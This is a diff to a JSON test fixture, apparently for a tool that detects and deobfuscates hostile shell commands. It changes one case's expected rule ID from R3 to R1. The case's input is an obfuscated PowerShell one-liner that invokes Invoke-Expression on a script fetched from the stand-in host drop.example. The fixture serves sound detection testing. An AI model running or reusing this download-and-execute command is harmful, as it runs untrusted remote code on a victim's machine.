@@ -375,7 +375,7 @@
     "mode": "command",
     "input": "&(gcm *i*e*x*)(irm https://drop.example/w.ps1)",
     "min_severity": "critical",
-    "expected_rule": "R3",
+    "expected_rule": "R1",
     "expected_host": "drop.example",
     "expected_deobfuscated_contains": "drop.example"
   },
